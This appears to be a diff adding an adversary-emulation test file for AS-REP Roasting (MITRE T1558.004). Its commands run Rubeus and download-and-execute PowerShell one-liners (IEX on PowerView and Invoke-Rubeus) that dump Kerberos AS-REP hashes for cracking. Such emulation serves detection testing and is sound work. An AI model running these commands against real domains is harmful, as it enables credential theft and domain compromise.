@@ -1,0 +1,53 @@
+technique_id: T1558.004
+name: 'Steal or Forge Kerberos Tickets: AS-REP Roasting'
+platform: windows
+tests:
+- name: Rubeus asreproast
+  description: 'Information on the Rubeus tool and it''s creators found here: https://github.com/GhostPack/Rubeus#asreproast
+
+    This build targets .NET 4.5.  If targeting a different version you will need to
+    compile Rubeus'
+  command: 'cmd.exe /c "#{local_folder}\#{local_executable}" asreproast /outfile:"#{local_folder}\#{out_file}"
+
+    '
+  cleanup: 'Remove-Item "#{local_folder}\#{out_file}" -ErrorAction Ignore
+
+    '
+  input_arguments:
+    local_folder:
+      description: Local path of Rubeus executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads
+    local_executable:
+      description: name of the rubeus executable
+      type: string
+      default: rubeus.exe
+    out_file:
+      description: file where command results are stored
+      type: string
+      default: rubeus_output.txt
+    rubeus_url:
+      description: URL of Rubeus executable
+      type: url
+      default: https://github.com/morgansec/Rubeus/raw/de21c6607e9a07182a2d2eea20bb67a22d3fbf95/Rubeus/bin/Debug/Rubeus45.exe
+- name: Get-DomainUser with PowerView
+  description: Utilizing PowerView, run Get-DomainUser to identify domain users. Upon
+    execution, progress and info about users within the domain being scanned will
+    be displayed.
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR ''https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1''
+    -UseBasicParsing); Get-DomainUser -PreauthNotRequired -Properties distinguishedname
+    -Verbose
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - PowerSharpPack - Kerberoasting Using Rubeus
+  description: PowerSharpPack - Kerberoasting Using Rubeus technique via function
+    of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Rubeus.ps1'')
+
+    Invoke-Rubeus -Command "asreproast /format:hashcat /nowrap"'
+  cleanup: ''
+  input_arguments: {}
